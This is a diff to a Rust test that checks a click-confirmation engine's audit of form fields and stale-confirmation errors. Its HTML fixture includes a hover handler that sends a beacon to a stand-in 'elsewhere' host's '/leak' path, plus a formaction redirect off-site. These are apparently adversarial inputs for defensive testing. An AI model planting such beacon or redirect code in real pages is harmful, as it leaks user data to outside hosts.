@@ -429,7 +429,7 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
     let long = "x".repeat(101);
     let clipped = format!("{}…", &long[..99]);
     let html = format!(
-        r#"<form method="post">Refundable until one week before arrival<input type="number" aria-label="Deadline" aria-valuenow="7"><select aria-label="Policy" name="policy" aria-checked="false"><option value="strict">Strict</option></select><button><span>Save</span></button><button formaction="https://elsewhere.example">Redirect</button></form>
+        r#"<form method="post" action="?step=saved">Refundable until one week before arrival<input type="number" aria-label="Deadline" aria-valuenow="7"><select aria-label="Policy" name="policy" aria-checked="false"><option value="strict">Strict</option></select><button><span>Save</span></button><button formaction="https://elsewhere.example">Redirect</button></form>
         <form><button><label for="other">Label</label></button></form><button id="other">Other</button>
         <form><button onmouseenter="navigator.sendBeacon('{elsewhere}/leak'); this.formAction='https://elsewhere.example'">Hover</button></form>
         <script>customElements.define('x-terms', class extends HTMLElement {{ static formAssociated = true }})</script>
@@ -512,17 +512,18 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
         if use_original && name == "Save" {
             result.unwrap();
             assert_eq!(audit["gate"]["standing"], revision);
-            let fields = judge.last_action()["fields"].to_string();
+            let shown = judge.last_action();
+            let fields: Vec<_> = shown["fields"].as_array().unwrap().iter().collect();
+            assert_eq!(fields[0], "spinbutton \"Deadline\": empty");
+            let policy = fields[1].as_str().unwrap();
+            assert!(policy.starts_with("combobox \"Policy\" (submitted as \"policy\")"));
+            assert!(policy.contains("Strict") && policy.contains("strict"));
             assert!(
-                fields.contains("Deadline") && fields.contains("empty"),
-                "{fields}"
+                fields[2]
+                    .as_str()
+                    .unwrap()
+                    .ends_with("/review?step=saved\"")
             );
-            assert!(
-                fields.contains("Strict") && fields.contains("strict"),
-                "{fields}"
-            );
-            assert!(fields.contains("submitted as"), "{fields}");
-            assert!(!fields.contains('7'), "{fields}");
         } else {
             assert_eq!(result.unwrap_err().code, "confirm_stale");
         }
